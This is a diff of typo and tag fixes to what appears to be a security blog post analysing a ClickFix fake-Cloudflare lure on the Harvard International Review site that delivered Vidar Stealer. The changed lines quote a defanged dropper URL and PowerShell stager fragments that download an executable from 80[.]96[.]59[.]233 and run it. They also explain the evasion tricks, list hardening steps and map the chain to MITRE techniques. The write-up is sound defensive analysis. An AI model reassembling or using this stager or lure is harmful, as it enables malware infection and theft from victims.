@@ -1,9 +1,9 @@
 ---
 layout: default
-title: Harvard Cloudflare blalbalbla
+title: Harvard International Review Website Compromise
 lang: en
 categories: [en, security]
-tags: [Social Engineering, Cloudflare, ClickFix, Vidar Stealer, Powershell, OSINT, Powershell]
+tags: [Social Engineering, Cloudflare, ClickFix, Vidar Stealer, OSINT, Powershell]
 translation_key: Harvard-Cloudflare
 ---
 
@@ -21,7 +21,7 @@ translation_key: Harvard-Cloudflare
 <p>Publication Date: Dec. 17 2026</p>
 
 <h2>Executive Summary</h2>
-<p>On Apr. 22 2026, while visiting the Harvard International Review website (<code>hxxps://hir[.]harvard[.]edu</code>), I observed a live ClickFix social engineering compromise imersonating a Cloudflare Verification prompt. Instead of loading the legitimate page, a full-screen overlay instructed visitors to copy and paste a hidden Powershell command into the Windows Run dialog box (Win + R).</p>
+<p>On Apr. 22 2026, while visiting the Harvard International Review website (<code>hxxps://hir[.]harvard[.]edu</code>), I observed a live ClickFix social engineering compromise impersonating a Cloudflare Verification prompt. Instead of loading the legitimate page, a full-screen overlay instructed visitors to copy and paste a hidden Powershell command into the Windows Run dialog box (Win + R).</p>
 
 <p>Rather than an isolated attack against a single website, pivoting the analysis revealed that the compromise was part of a larger, multi-vector malware distribution campaign hosted on offshore infrastructure provider Alexhost SRL (AS200019) delivering Vidar Stealer, a common infostealer malware.</p>
 
@@ -72,7 +72,7 @@ translation_key: Harvard-Cloudflare
 <p>Public historical scans of <code>hir[.]harvard[.]edu</code> on urlscan.io from April 2026 returned clean pages with no malicious overlay. The discrepancy between the scans and the overlay seen by site visitors strongly indicates that the injected loader used fingerprinting (filtering out known datacenter ASNs, headless browser user agents, or direct non-search-engine referrers) to evade automatic security crawlers while serving the exploit to real visitors.</p>
 
 <h3>Stage 2: External Javascript Dropper (<code>sleestak_payload_1[.]js</code>)</h3>
-<p>Pivoting through VirusTotal Referring Files and urlscan.io transaction logs uncovered the external JavaScript dropper hosted on a seperate compromised third-party domain:</p>
+<p>Pivoting through VirusTotal Referring Files and urlscan.io transaction logs uncovered the external JavaScript dropper hosted on a separate compromised third-party domain:</p>
 
 <ul>
 	<li>Dropper URL: <code>hxxp://www[.]xanaradvisors[.]com/sleestak_payload_1[.]js</code></li>
@@ -82,9 +82,9 @@ translation_key: Harvard-Cloudflare
 <p>When triggered on a qualifying victim's browser, <code>sleestak_payload_1[.]js</code> renders a convincing fake Cloudflare CAPTCHA overlay above the legitimate webpage. When visitors interact with the prompt to "verify" they are human, the script abuses the browser's navigator.clipboard.writeText() API to silently write an obfuscated PowerShell command directly into the victim's clipboard.</p>
 
 <h3>Stage 3: Social Engineering (Win + R bypass)</h3>
-<p>The fake CLoudflare prompt instructs the users to complete verification by pressing Win + R, Ctrl + V, and Enter.</p>
+<p>The fake Cloudflare prompt instructs the users to complete verification by pressing Win + R, Ctrl + V, and Enter.</p>
 
-<p>By convincing the victim to paste and execute the command directly in Window's Run Dialog box, the attacker completely bypasses browser-level protections because the program runs directly under explorer.exe. </p>
+<p>By convincing the victim to paste and execute the command directly in Windows Run Dialog box, the attacker completely bypasses browser-level protections because the program runs directly under explorer.exe. </p>
 
 <h3>Stage 4: PowerShell Stager Deobfuscation</h3>
 <p>Inspecting the clipboard contents revealed the exact execution string staged by the JavaScript dropper:</p>
@@ -94,9 +94,9 @@ translation_key: Harvard-Cloudflare
 <p>Each flag in the one-liner serves a different purpose.</p>
 <ul>
 	<li><code>cmd /c start /min ""</code>: Invokes a Command Prompt in a minimized state so no console window visibly flashes across the screen.</li>
-	<li><code>powershell -WindowStyle Hidden -No Profile</code>: Spawns an invisible PowerShell child process while ignoring local profile user scripts (<code>-NoProfile</code>) to ensure clean, predictable execution.</li>
-	<li><code>$Upadk='%APPDATA%\setup[.]exe'</code>: Targets the user-writable <code>%APPDATA%</code> directory, allowing the stager to write and execute the program without triggering User Account Control (UAC) prompts or requiring Administrator privelages.</li>
-	<li><code>irm 80[.]96[.]59[.]233/u/setup[.]exe -o $Upadk</code>: Uses PowerShell's <code>Invoke Rest-Method (irm)</code> alias as a download cradle to retrieve the secondary payload over HTTP and save it to disk.</li>
+	<li><code>powershell -WindowStyle Hidden -NoProfile</code>: Spawns an invisible PowerShell child process while ignoring local profile user scripts (<code>-NoProfile</code>) to ensure clean, predictable execution.</li>
+	<li><code>$Upadk='%APPDATA%\setup[.]exe'</code>: Targets the user-writable <code>%APPDATA%</code> directory, allowing the stager to write and execute the program without triggering User Account Control (UAC) prompts or requiring Administrator privilages.</li>
+	<li><code>irm 80[.]96[.]59[.]233/u/setup[.]exe -o $Upadk</code>: Uses PowerShell's <code>Invoke-RestMethod (irm)</code> alias as a download cradle to retrieve the secondary payload over HTTP and save it to disk.</li>
 	<li><code>& $Upadk</code>: Immediately executes the downloaded <code>setup[.]exe</code> program using the call operator (&).</li>
 	<li><code># Press ENTER to complete the verification process</code>: Exploits PowerShell's comment syntax (#) to pad the right side of the command string. Because Windows Run input field is narrow, the padding comment pushes the malicious commands out of the view to the left, leaving only actionable instructions to the victim.</li>
 </ul>
@@ -125,7 +125,7 @@ translation_key: Harvard-Cloudflare
 <p>Because ClickFix attacks rely on human interaction to bypass perimeter and browser controls, defenders must apply layered endpoint hardening to break the execution chain:</p>
 <ol>
 	<li><strong>Disable the Windows Run Dialog (NoRun)</strong>: For standard non-administrative users, disable <code>Win + R</code> via Group Policy (User Configuration > Administrative Templates > Start Menu and Taskbar > Remove Run menu from Start Menu). This sets <code>HKCU\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\NoRun</code> to 1 and removes the primary execution vector for ClickFix lures.</li>
-	<li><strong>2. Enforce PowerShell Constrained Language Mode (CLM)</strong>: Deploy AppLocker or Windows Defender Application Control (WDAC) script rules so that untrusted PowerShell sessions run in Constrained Language Mode, restricting access to arbitrary .NET APIs and network download cradles.</li>
+	<li><strong>Enforce PowerShell Constrained Language Mode (CLM)</strong>: Deploy AppLocker or Windows Defender Application Control (WDAC) script rules so that untrusted PowerShell sessions run in Constrained Language Mode, restricting access to arbitrary .NET APIs and network download cradles.</li>
 	<li><strong>Enable Attack Surface Reduction (ASR) Rules</strong>: Ensure Microsoft Defender ASR rules for blocking obfuscated scripts <code>(5BEB7EFE-FD9A-4556-801D-275E5FFC04CC)</code> and blocking executable content from webmail/browsers are set to Block mode.</li>
 	<li><strong>Restrict Browser Clipboard & Script Execution</strong>: Configure enterprise browser policies (DefaultClipboardSetting) to prevent websites from silently writing to the system clipboard without explicit user permission. Website administrators should enforce strict Content Security Policy (CSP) headers to prevent unauthorized external scripts from loading.</li>
 </ol>
@@ -166,7 +166,7 @@ translation_key: Harvard-Cloudflare
 		<td>Hidden PowerShell window executes download cradle <code>(irm)</code>.</td>
 	</tr>
 	<tr>
-		<td>Command & Control (2C)</td>
+		<td>Command & Control (C2)</td>
 		<td>T1105</td>
 		<td>Ingress Tool Transfer</td>
 		<td>Secondary Payload <code>setup[.]exe</code> retrieved from <code>80[.]96[.]59[.]233</code>.</td>
